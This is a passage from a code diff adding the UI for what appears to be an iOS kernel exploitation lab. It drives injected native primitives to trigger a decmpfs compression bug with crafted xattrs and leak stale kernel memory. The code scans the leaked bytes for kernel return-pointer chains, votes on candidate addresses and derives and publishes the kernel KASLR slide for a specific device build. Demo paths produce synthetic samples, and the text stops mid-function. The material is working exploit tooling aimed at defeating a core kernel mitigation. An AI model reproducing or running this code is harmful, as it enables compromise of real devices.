+    out("kaslrOut", "  stats: " + kaslrStatsSummary(st, { frameRecords: scan.frameRecords, stackPages: scan.stackPages }));
+    if (Array.isArray(st.bandLos) && st.bandLos.length) {
+      var bl = st.bandLos.slice(0, 8).join(", ") +
+        (st.bandLos.length > 8 ? " … (+" + (st.bandLos.length - 8) + ")" : "");
+      out("kaslrOut", "  bandLos (" + st.bandLos.length + "): " + bl);
+    }
+    var dl = kaslrChainDetailLines(st, "  ");
+    for (var i = 0; i < dl.length; i++) out("kaslrOut", dl[i]);
+    var pl = kaslrPreviewLines(r, st, k);
+    for (var j = 0; j < pl.length; j++) out("kaslrOut", pl[j]);
+  }
+  if (r.close) out("kaslrOut", "  close: ok=" + r.close.ok + " · closed=" + r.close.closed + " · failed=" + r.close.failed);
+  if (r.unlink) out("kaslrOut", "  unlink: ok=" + r.unlink.ok + (r.unlink.e ? " · e=" + r.unlink.e : ""));
+  if (!r.ok && r.e) out("kaslrOut", "  detail: " + cipcPretty(r));
+  return { st: st, scan: scan, view: view };
+}
+function kaslrLogRunSample(label, r, st, scan, k, logPreview) {
+  out("kaslrOut", label + " ok=" + (r && r.ok) + (r && r.e ? " · e=" + r.e : "") +
+    (st ? " · " + kaslrStatsSummary(st, { frameRecords: scan.frameRecords, stackPages: scan.stackPages }) : " · stats: none"));
+  if (st && Array.isArray(st.bandLos) && st.bandLos.length) {
+    out("kaslrOut", "  bandLos: " + st.bandLos.slice(0, 6).join(", ") +
+      (st.bandLos.length > 6 ? " … (+" + (st.bandLos.length - 6) + ")" : ""));
+  }
+  if (st) {
+    var dl = kaslrChainDetailLines(st, "  ");
+    for (var i = 0; i < dl.length; i++) out("kaslrOut", dl[i]);
+  }
+  if (logPreview && st) {
+    var pl = kaslrPreviewLines(r, st, k);
+    for (var j = 0; j < pl.length; j++) out("kaslrOut", pl[j]);
+  }
+}
+
+/* ---- memory-only KASLR slide display (window.kaslrSlide) ---- */
+function fmtHex8(v) {
+  if (v == null || v === "" || v === "—") return "—";
+  var n = null;
+  if (typeof v === "number") {
+    if (isFinite(v)) n = v >>> 0;
+  } else if (typeof v === "bigint") {
+    n = Number(v & 0xffffffffn);
+  } else {
+    var s = String(v).trim();
+    try {
+      if (/^0x[0-9a-f]+$/i.test(s)) n = Number(BigInt(s) & 0xffffffffn);
+      else if (/^\d+$/.test(s)) n = Number(s) >>> 0;
+      else if (/^[0-9a-f]+$/i.test(s)) n = parseInt(s, 16) >>> 0;
+    } catch (e) { n = null; }
+    if (n == null || !isFinite(n)) return s;
+  }
+  if (n == null || !isFinite(n)) return String(v);
+  return "0x" + (n >>> 0).toString(16).padStart(8, "0");
+}
+function slideHex(slide) {
+  try { return fmtHex8(slide); } catch (e) { return "0x00000000"; }
+}
+function normalizeKaslrRec(rec) {
+  if (typeof rec === "string" || typeof rec === "bigint" || typeof rec === "number")
+    rec = { slide: rec };
+  if (!rec || typeof rec !== "object") return null;
+  var raw = rec.slide, slide = null;
+  if (typeof raw === "number") {
+    if (isFinite(raw) && raw >= 0 && Math.floor(raw) === raw && raw <= 0xffffffff) slide = raw;
+  } else if (typeof raw === "bigint") {
+    if (raw >= 0n && raw <= 0xffffffffn) slide = Number(raw);
+  } else if (typeof raw === "string") {
+    var t = raw.trim();
+    if (/^0x[0-9a-f]{1,8}$/i.test(t) || /^\d+$/.test(t)) {
+      var n = Number(t);
+      if (isFinite(n) && n >= 0 && Math.floor(n) === n && n <= 0xffffffff) slide = n;
+    }
+  }
+  if (slide === null) return null;
+  rec.slide = slide;
+  try { delete rec.dsc; } catch (eD) { rec.dsc = undefined; }
+  return rec;
+}
+function getSavedKaslr() {
+  var rec = null;
+  try { rec = normalizeKaslrRec(window.kaslrSlide); } catch (e) {}
+  if (!rec) {
+    try {
+      var P = getP();
+      if (P && P !== window) rec = normalizeKaslrRec(P.kaslrSlide);
+    } catch (e) {}
+  }
+  return rec;
+}
+function saveKaslrResult(rec) {
+  window.kaslrSlide = rec;
+  return true;
+}
+/* Explicit agent/eval setter: sets both iframe and parent globals and updates
+ * the UI immediately (no polling required). Callable from the page/Console as
+ * window.setKaslrSlide({slide: 0x…, votes: 9, ...}) or via the iframe.
+ * slide is a JS integer number; dsc is read from the hold/status row. */
+function setKaslrSlide(rec) {
+  var n = normalizeKaslrRec(rec);
+  if (!n) return null;
+  if (n.v == null) n.v = 1;
+  try { window.kaslrSlide = n; } catch (e) {}
+  try {
+    var P = getP();
+    if (P && P !== window) {
+      P.kaslrSlide = n;
+      if (typeof P.setKaslrSlide !== "function")
+        P.setKaslrSlide = function (r) { return setKaslrSlide(r); };
+    }
+  } catch (eP) {}
+  try { updateKaslrSlideUI(); } catch (eU) {}
+  try { toast("KASLR slide set: " + slideHex(n.slide)); } catch (eT) {}
+  return n;
+}
+try {
+  window.setKaslrSlide = setKaslrSlide;
+  var _P = getP();
+  if (_P && _P !== window) _P.setKaslrSlide = function (r) { return setKaslrSlide(r); };
+} catch (eS) {}
+function kaslrRecordMode(rec) {
+  if (!rec || typeof rec !== "object") return null;
+  var raw = rec.xattrMode || rec.bug || rec.decmpfsMode;
+  if (!raw && (rec.mode === "lzfse" || rec.mode === "lzbitmap" ||
+               rec.mode === "LZFSE" || rec.mode === "LZBITMAP")) raw = rec.mode;
+  if (!raw) return null;
+  var id = normKaslrUiMode(raw);
+  if (!id) return null;
+  var m = KASLR_UI_MODES[id];
+  return { id: m.id, label: m.name, cve: m.cve };
+}
+function kaslrRecordModeText(rec) {
+  var m = kaslrRecordMode(rec);
+  if (!m) return "";
+  return rec && rec.cve ? m.label + " (" + rec.cve + ")" : m.label + " (" + m.cve + ")";
+}
+function refreshKaslrWidget() {
+  var el = $("wKaslr"), footEl = $("wFoot");
+  if (!el) return;
+  var rec = getSavedKaslr();
+  var m = rec ? kaslrRecordMode(rec) : null;
+  if (rec) {
+    el.textContent = slideHex(rec.slide);
+    var meta = (rec.votes != null ? rec.votes + " votes" : "saved") +
+      (rec.runnerUpVotes != null ? " · runner-up " + rec.runnerUpVotes : "") +
+      (m ? " · " + kaslrRecordModeText(rec) : "") +
+      (rec.demo ? " · demo data" : "");
+    el.title = "Kernel KASLR slide (saved): " + slideHex(rec.slide) + " · " + meta;
+  } else {
+    el.textContent = "—";
+    el.title = "Kernel KASLR slide — not set (set window.kaslrSlide; memory only)";
+  }
+  if (footEl) {
+    var base = footEl.getAttribute("data-base-foot");
+    if (base == null) { base = footEl.textContent || ""; footEl.setAttribute("data-base-foot", base); }
+    if (rec) {
+      var footBase = base || "";
+      if (m) {
+        var fparts = footBase.split(" · ");
+        if (fparts.length >= 2) fparts.shift();
+        footBase = fparts.join(" ");
+      }
+      var modeVotes = "";
+      if (m) {
+        modeVotes = m.label;
+        if (rec.votes != null)
+          modeVotes += " " + rec.votes + (rec.runnerUpVotes != null ? ":" + rec.runnerUpVotes : "");
+      }
+      var footText = m ? modeVotes + (footBase ? " · " + footBase : "") : footBase;
+      footEl.textContent = footText;
+      footEl.title = [m ? kaslrRecordModeText(rec) : "", base].filter(Boolean).join(" · ");
+    } else {
+      footEl.textContent = base;
+      footEl.title = base;
+    }
+  }
+}
+function kaslrMetaHtml(parts) {
+  return parts.map(function (p) { return '<span class="meta-item">' + esc(p) + '</span>'; }).join(" · ");
+}
+function wireKaslrCopy(el, label) {
+  if (!el) return;
+  function go() { kaslrCopyText(el.textContent, label); }
+  el.addEventListener("click", go);
+  el.addEventListener("keydown", function (ev) {
+    if (ev.key === "Enter" || ev.key === " ") { ev.preventDefault(); go(); }
+  });
+}
+function kaslrCopyText(text, label) {
+  var t = String(text == null ? "" : text).trim();
+  if (!t || t === "—") { try { toast(label + " is empty"); } catch (e0) {} return; }
+  function done() { try { toast(label + " copied: " + t); } catch (e1) {} }
+  function fallback() {
+    try {
+      var ta = document.createElement("textarea");
+      ta.value = t; ta.setAttribute("readonly", "");
+      ta.style.cssText = "position:fixed;left:-9999px;top:0;opacity:0";
+      (document.body || document.documentElement).appendChild(ta);
+      ta.select();
+      var ok = document.execCommand && document.execCommand("copy");
+      if (ta.parentNode) ta.parentNode.removeChild(ta);
+      if (ok) done(); else try { toast("Copy failed"); } catch (e2) {}
+    } catch (e3) { try { toast("Copy failed"); } catch (e4) {} }
+  }
+  try {
+    if (navigator.clipboard && typeof navigator.clipboard.writeText === "function")
+      navigator.clipboard.writeText(t).then(done, fallback);
+    else fallback();
+  } catch (e5) { fallback(); }
+}
+function updateKaslrSlideUI() {
+  var dscEl = $("kaslrDsc"), valEl = $("kaslrSlideVal"), bootEl = $("kaslrBootVal"), metaEl = $("kaslrSlideMeta");
+  if (!dscEl && !valEl && !bootEl && !metaEl) return;
+  var st = lastStatus || readStatus();
+  var dsc = (st && st.S) ? fmtHex8(st.S) : "—";
+  if (dscEl) dscEl.textContent = dsc;
+  var rec = getSavedKaslr();
+  if (valEl) valEl.textContent = rec ? slideHex(rec.slide) : "—";
+  if (bootEl) bootEl.textContent = (rec && rec.boot) ? String(rec.boot) : "—";
+  if (metaEl) {
+    if (rec) {
+      var parts = [];
+      var modeTxt = kaslrRecordModeText(rec);
+      if (modeTxt) parts.push(modeTxt);
+      if (rec.demo) parts.push("demo data");
+      if (rec.votes != null) parts.push(rec.votes + " votes");
+      if (rec.runnerUpVotes != null) parts.push("runner-up " + rec.runnerUpVotes + (rec.runnerUpSlide ? " (" + slideHex(rec.runnerUpSlide) + ")" : ""));
+      if (rec.wordCount != null) parts.push(rec.wordCount + " returns");
+      if (rec.chainCount != null) parts.push(rec.chainCount + " chain" + (rec.chainCount === 1 ? "" : "s"));
+      if (rec.elapsedMs != null) parts.push(rec.elapsedMs + " ms");
+      if (rec.ts) {
+        try { parts.push("at " + new Date(rec.ts).toISOString().replace("T", " ").slice(0, 19) + "Z"); } catch (e) {}
+      }
+      metaEl.innerHTML = kaslrMetaHtml(parts);
+    } else {
+      metaEl.textContent = "not published yet — call window.setKaslrSlide({slide, votes, boot})";
+    }
+  }
+  refreshKaslrWidget();
+}
+function doKaslrRefresh() {
+  kaslrUpdateErrno(false);
+  refreshKaslrStatus();
+  refreshKaslrWidget();
+  toast("Status refreshed");
+}
+
+/* ---- interactive decmpfs leak actions (explicit clicks only) ---- */
+function kaslrDemoView(seq, mode) {
+  mode = normKaslrUiMode(mode) || "lzfse";
+  var v = new Uint8Array(65536);
+  if (mode === "lzfse") {
+    for (var i = 0; i < 698; i++) v[i] = (0x80 + i % 26) & 0xff;
+    v[26] = 0x00;
+    for (var j = 698; j < 4096; j++) v[j] = (j * 37 + seq * 11) & 0xff;
+  } else {
+    /* LZBITMAP: no plaintext prefix; stale-page bytes across the whole sample. */
+    var x = (0x9e3779b9 ^ (seq * 0x45d9f3b) ^ 0x113910) >>> 0;
+    for (var a = 0; a < 4096; a++) {
+      x ^= x << 13; x ^= x >>> 17; x ^= x << 5;
+      v[a] = ((a >> 6) % 7 === 0) ? 0 : (x >>> 24) & 0xff;
+    }
+    for (var b = 0; b < 16; b++) v[b] = (b * 23 + seq * 7) & 0xff;
+  }
+  if (seq % 3 === 0) {
+    var put64 = function (off, val) {
+      for (var k = 0; k < 8; k++) v[off + k] = Number((val >> BigInt(8 * k)) & 0xffn);
+    };
+    var base = (mode === "lzfse" ? 16384 : 16384) + 0x1000;
+    if (mode === "lzfse") put64(base + 8, 0xefefe0004f6434ccn);
+    else put64(base + 8, 0xffffff8b8b3a7e30n);
+    put64(base, 0xfffffe0000001100n);
+    if (mode === "lzbitmap") {
+      put64(base + 0x200, 0xfffffe0000001300n);
+      put64(base + 0x208, 0xffffff8b8b3bfc80n);
+    }
+  }
+  return v;
+}
+function kaslrDemoSample(seq, mode) {
+  var id = normKaslrUiMode(mode) || "lzfse";
+  var m = KASLR_UI_MODES[id];
+  var view = kaslrDemoView(seq, id);
+  var scan = kaslrScanFrames(view);
+  var foreign, nonzero, firstForeign, kptrCount, chainPages, chainBest, bandLos;
+  var first32, bytes698;
+  if (id === "lzfse") {
+    foreign = 900 + seq * 137;
+    nonzero = 698 + foreign;
+    firstForeign = 26;
+    kptrCount = scan.frameRecords ? 3 : (seq % 4 === 1 ? 1 : 0);
+    chainPages = (seq % 5 === 4) ? 1 : 0;
+    chainBest = chainPages ? 4 : 0;
+    bandLos = scan.frameRecords ? ["0x4f6434cc", "0x4ef59804", "0x4ef58014"] :
+      (kptrCount ? ["0x12345678"] : []);
+    first32 = "808182838485868788898a8b8c8d8e8f90919293949596979899381a00000000000000000000000000000000000000000000000000000000000000";
+    bytes698 = "0001020304050607";
+  } else {
+    nonzero = 0; firstForeign = -1;
+    for (var i = 0; i < view.length; i++) {
+      if (view[i] !== 0) {
+        nonzero++;
+        if (firstForeign < 0) firstForeign = i;
+      }
+    }
+    foreign = nonzero;
+    kptrCount = scan.frameRecords ? 3 : 0;
+    chainPages = scan.frameRecords ? 1 : 0;
+    chainBest = chainPages ? 3 : 0;
+    bandLos = scan.frameRecords ? ["0x8b3a7e30", "0x8b3bfc80", "0x8b3a7480"] : [];
+    first32 = "";
+    for (var q = 0; q < 32; q++) first32 += (view[q] < 16 ? "0" : "") + view[q].toString(16);
+    bytes698 = "";
+    for (var r = 698; r < 730; r++) bytes698 += (view[r] < 16 ? "0" : "") + view[r].toString(16);
+  }
+  var st = {
+    ok: true, size: 65536, mode: id, cve: m.cve, plain: m.plain,
+    nonzero: nonzero, foreign: foreign, firstForeign: firstForeign,
+    pageNonzero: [nonzero, 0, 0, 0], pageForeign: [foreign, 0, 0, 0],
+    kptrCount: kptrCount, bandLos: bandLos, chainPages: chainPages, chainBest: chainBest,
+    chainDetails: chainPages ? [{ page: 1, off: 0x1000, len: 4, links: [
+      { off: 0x1000, ret: id === "lzfse" ? "0xefefe0004f6434cc" : "0xffffff8b8b3a7e30", retLo: id === "lzfse" ? "0x4f6434cc" : "0x8b3a7e30" },
+      { off: 0x1100, ret: id === "lzfse" ? "0xefefe0004ef59804" : "0xffffff8b8b3bfc80", retLo: id === "lzfse" ? "0x4ef59804" : "0x8b3bfc80" }
+    ] }] : [],
+    first32: first32, bytes698: bytes698
+  };
+  return {
+    ok: true, fd: 9, mode: id, cve: m.cve, path: DEMO_TMP + "/nckdemo_" + (seq + 1),
+    xattr: { ok: true, size: m.xattrBytes, name: "com.apple.decmpfs", mode: id,
+             cve: m.cve, compressionType: m.type },
+    flag: { ok: true, flags: "0x20" },
+    fstat: { ok: true, flags: 32, size: 65536 },
+    read: { ok: true, n: 65536 },
+    stats: st, bytes: view
+  };
+}
+function kaslrDemoOpenSession(mode) {
+  kaslrDemoSeq++;
+  var path = DEMO_TMP + "/ncksess_demo_" + kaslrDemoSeq;
+  var seq = kaslrDemoSeq;
+  var id = normKaslrUiMode(mode) || kaslrMode;
+  var m = KASLR_UI_MODES[id];
+  return {
+    ok: true, fd: 9, path: path, mode: id, cve: m.cve,
+    close: function () { return { ok: true, closed: 1, failed: 0 }; },
+    unlink: function () { return { ok: true }; },
+    truncate: function (len) { return { ok: true, size: len == null ? 1 : len }; },
+    sample: function () { return kaslrDemoSample(seq, kaslrMode); }
+  };
+}
+function kaslrYieldPaint() {
+  return new Promise(function (resolve) { setTimeout(resolve, 0); });
+}
+async function doKaslrOne() {
+  if (kaslrBusy) return;
+  if (!isHosted()) {
+    kaslrBusy = true; refreshKaslrStatus();
+    var dm = kaslrUiModeInfo(kaslrMode);
+    outReset("kaslrOut", "DEMO — synthetic local sample [" + dm.name + " · " + dm.cve + "] (no device calls, no held page)…");
+    var t0 = Date.now();
+    try {
+      await kaslrYieldPaint();
+      var r = kaslrDemoSample(0, kaslrMode);
+      var info = kaslrShowSample("DEMO sys.kaslr.one", r, null);
+      if (info && info.st) kaslrSetStats({
+        samples: 1, nonzero: info.st.nonzero, foreign: info.st.foreign,
+        chainPages: info.st.chainPages, chainBest: info.st.chainBest,
+        kptrCount: info.st.kptrCount, frameRecords: info.scan.frameRecords,
+        stackPages: info.scan.stackPages,
+        bandLos: Array.isArray(info.st.bandLos) ? info.st.bandLos.length : "—",
+        elapsedMs: Date.now() - t0
+      });
+      out("kaslrOut", "  DEMO RESULT: synthetic sample; no B2/device calls were made; no KASLR slide stored.");
+    } catch (e) {
+      out("kaslrOut", "DEMO one failed: " + String(e && e.message || e));
+    } finally {
+      kaslrBusy = false;
+      refreshKaslrStatus();
+    }
+    return;
+  }
+  var k = kaslrObj();
+  if (!k || typeof k.one !== "function") {
+    outReset("kaslrOut", "sys.kaslr.one unavailable — inject native-call/sys_extras.js and re-open Kernel; nothing called.");
+    return;
+  }
+  kaslrBusy = true; refreshKaslrStatus();
+  var lm = kaslrUiModeInfo(kaslrMode);
+  outReset("kaslrOut", "sys.kaslr.one({mode:\"" + lm.id + "\", unlink:true, returnBytes:true}) — fresh temp file; real B2 calls, ~1.4 MB+ footprint…");
+  var t1 = Date.now();
+  try {
+    await kaslrYieldPaint();
+    var res = k.one({ unlink: true, returnBytes: true, mode: kaslrMode });
+    var shown = kaslrShowSample("sys.kaslr.one", res, k);
+    if (shown && shown.st) kaslrSetStats({
+      samples: 1, nonzero: shown.st.nonzero, foreign: shown.st.foreign,
+      chainPages: shown.st.chainPages, chainBest: shown.st.chainBest,
+      kptrCount: shown.st.kptrCount, frameRecords: shown.scan.frameRecords,
+      stackPages: shown.scan.stackPages,
+      bandLos: Array.isArray(shown.st.bandLos) ? shown.st.bandLos.length : "—",
+      elapsedMs: Date.now() - t1
+    });
+    kaslrUpdateErrno(false);
+  } catch (e) {
+    out("kaslrOut", "sys.kaslr.one threw: " + String(e && e.message || e));
+  } finally {
+    kaslrBusy = false;
+    refreshKaslrStatus();
+  }
+}
+function doKaslrGates() {
+  if (!isHosted()) {
+    outReset("kaslrOut", "DEMO sys.kaslr.gates() — synthetic gates/constants (no device calls)…");
+    out("kaslrOut", "DEMO sys.kaslr.gates() => ok=true · base.ok=true (synthetic)");
+    var demoGates = ["sandboxContainerPathForPid", "open", "mkstempDprotected", "fsetxattr",
+      "fsetattrlist", "pread", "close", "fstat64", "unlink", "writev"];
+    for (var i = 0; i < demoGates.length; i++) out("kaslrOut", "  gate " + demoGates[i] + ": ok=true");
+    out("kaslrOut", "  constants: {\"plain\":698,\"size\":65536,\"mode\":\"lzfse\",\"kvaBand\":\"0xfffffe0000000000\"} (synthetic)");
+    out("kaslrOut", "  modes: lzfse (CVE-2026-132470, 58-byte) · lzbitmap (CVE-2026-113910, 370-byte); default=lzfse (synthetic)");
+    return;
+  }
+  var k = kaslrObj();
+  if (!k || typeof k.gates !== "function") {
+    outReset("kaslrOut", "sys.kaslr.gates unavailable — inject native-call/sys_extras.js and re-open Kernel.");
+    return;
+  }
+  outReset("kaslrOut", "calling sys.kaslr.gates() — reads B2 gates/constants (no leak sample)…");
+  try {
+    var r = k.gates();
+    if (!r || typeof r !== "object") { out("kaslrOut", "sys.kaslr.gates() => " + String(r)); return; }
+    out("kaslrOut", "sys.kaslr.gates() => ok=" + r.ok + (r.base ? " · base.ok=" + r.base.ok : ""));
+    var rows = r.gates && typeof r.gates === "object" ? r.gates : {};
+    var names = Object.keys(rows);
+    for (var j = 0; j < names.length; j++) {
+      var g = rows[names[j]] || {};
+      out("kaslrOut", "  gate " + names[j] + ": ok=" + g.ok + (g.why ? " · why=" + g.why : ""));
+    }
+    if (r.constants && typeof r.constants === "object") out("kaslrOut", "  constants: " + cipcPretty(r.constants));
+    if (r.modes && typeof r.modes === "object") {
+      var mIds = Object.keys(r.modes);
+      for (var mi = 0; mi < mIds.length; mi++) {
+        var mm = r.modes[mIds[mi]] || {};
+        out("kaslrOut", "  mode " + mIds[mi] + ": " + (mm.name || "") + " (" + (mm.cve || "") + ") · type=" + (mm.compressionType != null ? mm.compressionType : "—") + " · plain=" + (mm.plain != null ? mm.plain : "—") + " · xattr=" + (mm.xattrBytes != null ? mm.xattrBytes : "—") + "B");
+      }
+    }
+    if (r.defaultMode) out("kaslrOut", "  defaultMode: " + r.defaultMode);
+    if (r.xattrHex != null) out("kaslrOut", "  xattrHex: " + String(r.xattrHex).length / 2 + " bytes · " + String(r.xattrHex).slice(0, 32) + "…");
+  } catch (e) {
+    out("kaslrOut", "sys.kaslr.gates threw: " + String(e && e.message || e));
+  }
+}
+function doKaslrContainer() {
+  if (!isHosted()) {
+    kaslrPaths.root = DEMO_TMP.replace(/\/tmp$/, "");
+    kaslrPaths.tmp = DEMO_TMP;
+    outReset("kaslrOut", "DEMO sys.kaslr.containerPath() => root=" + kaslrPaths.root + " · tmp=" + kaslrPaths.tmp + " (synthetic, no device calls)");
+    updateKaslrPathsUI();
+    return;
+  }
+  var k = kaslrObj();
+  if (!k || typeof k.containerPath !== "function") {
+    outReset("kaslrOut", "sys.kaslr.containerPath unavailable — inject native-call/sys_extras.js and re-open Kernel.");
+    return;
+  }
+  outReset("kaslrOut", "calling sys.kaslr.containerPath() — native B2 sandboxContainerPathForPid call…");
+  try {
+    var r = k.containerPath();
+    if (r && r.ok) {
+      kaslrPaths.root = r.root;
+      kaslrPaths.tmp = r.root + "/tmp";
+      out("kaslrOut", "sys.kaslr.containerPath() => root=" + r.root + " · tmp=" + kaslrPaths.tmp + (r.cached ? " (cached)" : ""));
+    } else out("kaslrOut", "sys.kaslr.containerPath() => " + cipcPretty(r));
+    updateKaslrPathsUI();
+  } catch (e) {
+    out("kaslrOut", "sys.kaslr.containerPath threw: " + String(e && e.message || e));
+  }
+}
+function doKaslrHoldErrno() {
+  if (!isHosted()) {
+    outReset("kaslrOut", "DEMO hold / errno: no held page; sys.errno() unavailable (synthetic only).");
+    updateKaslrPathsUI();
+    return;
+  }
+  var h = kaslrHoldInfo();
+  outReset("kaslrOut", "hold state: w18status=" + (h.w18status != null ? h.w18status : "—") +
+    " · pg=" + (h.pg != null ? h.pg : "—") + " · S=" + (h.S != null ? h.S : "—"));
+  kaslrUpdateErrno(true);
+  updateKaslrPathsUI();
+}
+function doKaslrHelp() {
+  outReset("kaslrOut", "sys.kaslr primitives / console cheat sheet…");
+  var k = kaslrObj();
+  var keys = [];
+  if (k) { try { keys = Object.keys(k); } catch (e) {} }
+  out("kaslrOut", "methods (" + (keys.length || KASLR_HELP_METHODS.length) + "): " + (keys.length ? keys.join(", ") : KASLR_HELP_METHODS.join(", ")));
+  if (k) {
+    out("kaslrOut", "VERSION=" + (k.VERSION != null ? k.VERSION : "—") +
+      " · PLAIN=" + (k.PLAIN != null ? k.PLAIN : "—") +
+      " · SIZE=" + (k.SIZE != null ? k.SIZE : "—") +
+      " · DEFAULT_MODE=" + (k.DEFAULT_MODE != null ? k.DEFAULT_MODE : "—") +
+      (k.MODES ? " · MODES=" + Object.keys(k.MODES).join(",") : "") +
+      (k.XATTR_HEX != null ? " · XATTR_HEX=" + String(k.XATTR_HEX).length / 2 + " bytes (" + String(k.XATTR_HEX).slice(0, 32) + "…)" : "") +
+      (k.LZBITMAP_XATTR_HEX != null ? " · LZBITMAP_XATTR_HEX=" + String(k.LZBITMAP_XATTR_HEX).length / 2 + " bytes" : ""));
+    try {
+      if (k.state && typeof k.state === "object" && k.state.kvaBand != null) {
+        var band = k.state.kvaBand;
+        out("kaslrOut", "kvaBand=" + (typeof band === "bigint" ? "0x" + band.toString(16) : String(band)));
+      }
+    } catch (eS) {}
+  } else {
+    out("kaslrOut", "window.sys.kaslr is not present on this page (demo or not injected).");
+  }
+  var p = prims();
+  if (p && p.sys && typeof p.sys.help === "function") {
+    try {
+      var hp = p.sys.help();
+      if (hp && hp.kaslr) out("kaslrOut", "sys.help().kaslr: " + hp.kaslr);
+      if (hp && hp.errno) out("kaslrOut", "sys.help().errno: " + hp.errno);
+    } catch (eH) {}
+  }
+  out("kaslrOut", "analyze(bytes, opts): scans a 64 KiB sample; reports nonzero/foreign/pageForeign/bandLos + 0xfffffe frame chains (>=3 links) with chainDetails/retLo links.");
+  out("kaslrOut", "one(opts): fresh temp file sample (mkstemp + fsetxattr opts.mode xattr + fsetattrlist UF_COMPRESSED + fstat + 64 KiB pread + analyze + close; mode lzfse=58-byte bvxn/plain698, lzbitmap=370-byte ZBM/plain0; opts.unlink removes the temp file; opts.returnBytes/returnHex capture the sample).");
+  out("kaslrOut", "openSession(opts)/sampleOn(sess, opts): reuse one open temp file for ~3 B2 calls (~1.4 MB footprint) per draw; run(n, {maxMs, keep:true}) wraps this loop.");
+  out("kaslrOut", "truncatePath(path, 1)/ftruncateFd(fd, 1): shrink pressure/temp files (unlink is sandbox-denied). sys.errno() reads static libsystem _errno; sys.b2 exposes the full B2 dispatcher.");
+  out("kaslrOut", "Kernel · decmpfs leak lab: manual controls only. Run one debug leak draw is a single fresh-file draw; session/temp cleanup and gates/paths/hold are for inspection. The explicit Derive KASLR slide button collects chain returns in memory (if none are collected, it runs the fresh-chain hunt up to 300 fresh-file draws on click only), lazy-loads exact iPhone19,7 24A446 candidates on click only, votes low 32 bits, and publishes a decisive current-boot slide via window.setKaslrSlide({slide:<number>, votes, runnerUpVotes, runnerUpSlide, boot, wordCount, chainCount}) — numeric slide, no dsc, memory only. No auto-run on page load, no web storage.");
+  out("kaslrOut", "console snippets (also in the cheat sheet below):");
+  for (var i = 0; i < KASLR_CONSOLE_SNIPPETS.length; i++) out("kaslrOut", "  " + KASLR_CONSOLE_SNIPPETS[i]);
+  out("kaslrOut", "Full primitives remain available in the Console app / Web Inspector; this UI never removes or limits them. Leak samples/runs collect words in memory only; only an explicit Derive click touches candidate data, and decisive votes publish the numeric slide via window.setKaslrSlide (memory only).");
+}
+
+/* ---- in-page derive: lazy exact d23 candidates, flat Uint32Array buckets ---- */
+function kaslrValidS(S) {
+  if (S == null) return false;
+  var t = String(S).trim();
+  if (!/^0x[0-9a-f]+$/i.test(t)) return false;
+  try { return BigInt(t) !== 0n; } catch (e) { return false; }
+}
+function kaslrDeriveBaseline() {
+  var st = null;
+  try { st = readStatus(); } catch (e) {}
+  var P = getP(), w18 = null, pg = null, S = null;
+  try { if (P && typeof P.w18status !== "undefined") w18 = P.w18status; } catch (e1) {}
+  try { if (P && P.__pg) pg = P.__pg.g; } catch (e2) {}
+  if (st && st.S && st.S !== "—") S = String(st.S);
+  else {
+    try {
+      if (P && P.__pg && P.__pg.S != null)
+        S = (typeof P.__pg.S === "bigint") ? "0x" + P.__pg.S.toString(16) : String(P.__pg.S);
+    } catch (e3) {}
+  }
+  var k = kaslrObj();
+  var problems = [];
+  if (!isHosted()) problems.push("not a live hosted page (standalone demo has no held baseline)");
+  if (!k) problems.push("window.sys.kaslr missing");
+  if (String(w18) !== "ready") problems.push("w18status=" + (w18 != null ? String(w18) : "—") + " (need ready)");
+  if (pg !== 1) problems.push("pg.g=" + (pg != null ? String(pg) : "—") + " (need 1)");
+  if (!kaslrValidS(S)) problems.push("S=" + (S != null ? String(S) : "—") + " (invalid)");
+  return { ok: problems.length === 0, problems: problems, w18status: w18, pg: pg, S: S, st: st };
+}
+function kaslrBootSources() {
+  var a = "", b = "";
+  try {
+    var st = lastStatus || readStatus();
+    if (st && st.boot_session) a = String(st.boot_session).trim();
+  } catch (e) {}
+  try {
+    if (typeof bootState !== "undefined" && bootState && bootState.bootSession)
+      b = String(bootState.bootSession).trim();
+  } catch (e2) {}
+  return { status: a, bootState: b };
+}
+async function kaslrResolvePageBoot() {
+  var src = kaslrBootSources();
+  var fetched = "";
+  try {
+    var r = await hostCallAsync("netFetch", ["/status"], null);
+    if (r && r.ok) {
+      var body = String(r.body != null ? r.body : (r.preview || ""));
+      var j = null;
+      try { j = body ? JSON.parse(body) : null; } catch (e) { j = null; }
+      if (!j || typeof j !== "object") return { ok: false, reason: "/status JSON unreadable" };
+      var fb = j.boot_session || (j.telemetry && j.telemetry.boot_session) || "";
+      if (!fb) return { ok: false, reason: "/status missing boot_session" };
+      fetched = String(fb).trim();
+    }
+  } catch (eF) {}
+  if (fetched) {
+    /* Fresh /status is authoritative; sync cached bootState/lastStatus so a
+     * stale page-load cache (e.g. boot lock updated after the page opened)
+     * cannot falsely block publish or leave BOOT showing the previous boot. */
+    try {
+      if (typeof bootState !== "undefined" && bootState && typeof bootState === "object") {
+        bootState.bootSession = fetched;
+        bootState.fetchedAt = Date.now();
+      }
+    } catch (eB) {}
+    try {
+      if (lastStatus && typeof lastStatus === "object") lastStatus.boot_session = fetched;
+    } catch (eL) {}
+  }
+  var pairs = [];
+  if (src.status && src.status !== fetched)
+    pairs.push({ label: "lastStatus.boot_session", value: src.status });
+  if (fetched) pairs.push({ label: "/status boot_session", value: fetched });
+  if (!fetched && src.bootState)
+    pairs.push({ label: "bootState.bootSession", value: src.bootState });
+  if (!pairs.length) return { ok: false, reason: "boot_session missing (lastStatus/bootState//status)" };
+  var first = pairs[0];
+  for (var i = 1; i < pairs.length; i++) {
+    if (pairs[i].value !== first.value)
+      return { ok: false, reason: "boot mismatch: " + first.label + "=" + first.value +
+        " vs " + pairs[i].label + "=" + pairs[i].value };
+  }
+  return { ok: true, boot: first.value };
+}
+function kaslrValidateDataMeta(meta) {
+  if (!meta || typeof meta !== "object")
+    return { ok: false, error: "KASLR_SLIDE_DATA missing or malformed" };
+  var E = KASLR_DERIVE_EXPECT;
+  function bad(field, want, got) {
+    return { ok: false, error: "metadata mismatch: " + field + " expected " + want + " got " + String(got) };
+  }
+  if (String(meta.kernel_uuid) !== E.kernel_uuid)
+    return bad("kernel_uuid", E.kernel_uuid, meta.kernel_uuid);
+  if (meta.encoding !== E.encoding)
+    return bad("encoding", E.encoding, meta.encoding);
+  if (meta.pointer_encoding !== E.pointer_encoding)
+    return bad("pointer_encoding", E.pointer_encoding, meta.pointer_encoding);
+  if (Number(meta.slide_align) !== E.slide_align)
+    return bad("slide_align", "0x" + E.slide_align.toString(16), meta.slide_align);
+  if (Number(meta.nslides) !== E.nslides)
